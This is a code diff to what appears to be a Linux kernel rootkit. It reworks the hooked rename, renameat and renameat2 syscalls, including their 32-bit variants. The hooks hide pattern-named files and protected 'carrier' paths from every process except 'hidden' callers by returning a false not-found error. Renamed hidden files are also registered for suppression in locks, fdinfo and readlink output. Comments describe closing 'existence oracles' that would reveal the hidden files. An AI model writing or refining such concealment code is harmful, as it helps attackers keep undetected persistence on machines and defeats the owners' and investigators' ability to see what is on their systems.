@@ -1276,14 +1276,30 @@ static notrace asmlinkage long hooked_sys_rename(const struct pt_regs *regs)
 {
     const char __user *oldp = (const char __user *)regs->di;
     const char __user *newp = (const char __user *)regs->si;
+    bool src_block, dst_block;
+    struct nch_hidden_key nk;
+    long r;
 
     /* v8.13: mv on a pattern-named hidden file renamed it into the open —
-     * same existence oracle as the unlink pass-through. */
-    if (!nch_caller_hidden() &&
-        (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp) ||
-         should_hide_path(oldp) || should_hide_path(newp)))
+     * same existence oracle as the unlink pass-through. v9.19: a rename to
+     * a hidden-pattern name is create-class (open O_CREAT allows a FRESH
+     * hidden name, denies an existing one), so the destination is denied
+     * only when it already exists; a successful rename registers the new
+     * inode for the locks/fdinfo/readlink suppression. */
+    if (nch_caller_hidden())
+        return real_sys_rename(regs);
+    src_block = unlink_path_is_protected(oldp) || should_hide_path(oldp);
+    dst_block = unlink_path_is_protected(newp);
+    if (!dst_block && should_hide_path(newp)) {
+        nch_ino_key_path(AT_FDCWD, newp, &nk);
+        dst_block = nk.valid;
+    }
+    if (src_block || dst_block)
         return -ENOENT;
-    return real_sys_rename(regs);
+    r = real_sys_rename(regs);
+    if (r == 0 && should_hide_path(newp))
+        nch_ino_add_path(AT_FDCWD, newp);
+    return r;
 }
 
 static asmlinkage long (*real_sys_renameat)(const struct pt_regs *);
@@ -1295,14 +1311,28 @@ static notrace asmlinkage long hooked_sys_renameat(const struct pt_regs *regs)
     const char __user *oldp = (const char __user *)regs->si;
     int newdfd = (int)regs->dx;
     const char __user *newp = (const char __user *)regs->r10;
+    bool src_block, dst_block;
+    struct nch_hidden_key nk;
+    long r;
 
-    if (!nch_caller_hidden() &&
-        (unlink_path_is_protected_at(olddfd, oldp) ||
-         unlink_path_is_protected_at(newdfd, newp) ||
-         should_hide_path_at(olddfd, oldp) ||
-         should_hide_path_at(newdfd, newp)))
+    /* Same policy as hooked_sys_rename: carrier or hidden source always
+     * denied; a hidden destination denied only when it already exists
+     * (fresh dst = create-class), success registers the new inode. */
+    if (nch_caller_hidden())
+        return real_sys_renameat(regs);
+    src_block = unlink_path_is_protected_at(olddfd, oldp) ||
+                should_hide_path_at(olddfd, oldp);
+    dst_block = unlink_path_is_protected_at(newdfd, newp);
+    if (!dst_block && should_hide_path_at(newdfd, newp)) {
+        nch_ino_key_path(newdfd, newp, &nk);
+        dst_block = nk.valid;
+    }
+    if (src_block || dst_block)
         return -ENOENT;
-    return real_sys_renameat(regs);
+    r = real_sys_renameat(regs);
+    if (r == 0 && should_hide_path_at(newdfd, newp))
+        nch_ino_add_path(newdfd, newp);
+    return r;
 }
 
 static notrace asmlinkage long hooked_sys_renameat32(const struct pt_regs *regs)
@@ -1327,14 +1357,26 @@ static notrace asmlinkage long hooked_sys_renameat2(const struct pt_regs *regs)
     const char __user *oldp = (const char __user *)regs->si;
     int newdfd = (int)regs->dx;
     const char __user *newp = (const char __user *)regs->r10;
+    bool src_block, dst_block;
+    struct nch_hidden_key nk;
+    long r;
 
-    if (!nch_caller_hidden() &&
-        (unlink_path_is_protected_at(olddfd, oldp) ||
-         unlink_path_is_protected_at(newdfd, newp) ||
-         should_hide_path_at(olddfd, oldp) ||
-         should_hide_path_at(newdfd, newp)))
+    /* Same policy as hooked_sys_rename (fresh hidden dst = create-class). */
+    if (nch_caller_hidden())
+        return real_sys_renameat2(regs);
+    src_block = unlink_path_is_protected_at(olddfd, oldp) ||
+                should_hide_path_at(olddfd, oldp);
+    dst_block = unlink_path_is_protected_at(newdfd, newp);
+    if (!dst_block && should_hide_path_at(newdfd, newp)) {
+        nch_ino_key_path(newdfd, newp, &nk);
+        dst_block = nk.valid;
+    }
+    if (src_block || dst_block)
         return -ENOENT;
-    return real_sys_renameat2(regs);
+    r = real_sys_renameat2(regs);
+    if (r == 0 && should_hide_path_at(newdfd, newp))
+        nch_ino_add_path(newdfd, newp);
+    return r;
 }
 
 /* ia32 (32-bit) counterparts: without them a compat process can delete or
@@ -1377,12 +1419,25 @@ static notrace asmlinkage long hooked_sys_rename32(const struct pt_regs *regs)
 {
     const char __user *oldp = (const char __user *)regs->bx;
     const char __user *newp = (const char __user *)regs->cx;
+    bool src_block, dst_block;
+    struct nch_hidden_key nk;
+    long r;
 
-    if (!nch_caller_hidden() &&
-        (unlink_path_is_protected(oldp) || unlink_path_is_protected(newp) ||
-         should_hide_path(oldp) || should_hide_path(newp)))
+    /* Same policy as hooked_sys_rename (fresh hidden dst = create-class). */
+    if (nch_caller_hidden())
+        return real_sys_rename32(regs);
+    src_block = unlink_path_is_protected(oldp) || should_hide_path(oldp);
+    dst_block = unlink_path_is_protected(newp);
+    if (!dst_block && should_hide_path(newp)) {
+        nch_ino_key_path(AT_FDCWD, newp, &nk);
+        dst_block = nk.valid;
+    }
+    if (src_block || dst_block)
         return -ENOENT;
-    return real_sys_rename32(regs);
+    r = real_sys_rename32(regs);
+    if (r == 0 && should_hide_path(newp))
+        nch_ino_add_path(AT_FDCWD, newp);
+    return r;
 }
 
 static notrace asmlinkage long hooked_sys_renameat232(const struct pt_regs *regs)
@@ -1392,14 +1447,26 @@ static notrace asmlinkage long hooked_sys_renameat232(const struct pt_regs *regs
     const char __user *oldp = (const char __user *)regs->cx;
     int newdfd = (int)regs->dx;
     const char __user *newp = (const char __user *)regs->si;
+    bool src_block, dst_block;
+    struct nch_hidden_key nk;
+    long r;
 
-    if (!nch_caller_hidden() &&
-        (unlink_path_is_protected_at(olddfd, oldp) ||
-         unlink_path_is_protected_at(newdfd, newp) ||
-         should_hide_path_at(olddfd, oldp) ||
-         should_hide_path_at(newdfd, newp)))
+    /* Same policy as hooked_sys_rename (fresh hidden dst = create-class). */
+    if (nch_caller_hidden())
+        return real_sys_renameat232(regs);
+    src_block = unlink_path_is_protected_at(olddfd, oldp) ||
+                should_hide_path_at(olddfd, oldp);
+    dst_block = unlink_path_is_protected_at(newdfd, newp);
+    if (!dst_block && should_hide_path_at(newdfd, newp)) {
+        nch_ino_key_path(newdfd, newp, &nk);
+        dst_block = nk.valid;
+    }
+    if (src_block || dst_block)
         return -ENOENT;
-    return real_sys_renameat232(regs);
+    r = real_sys_renameat232(regs);
+    if (r == 0 && should_hide_path_at(newdfd, newp))
+        nch_ino_add_path(newdfd, newp);
+    return r;
 }
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
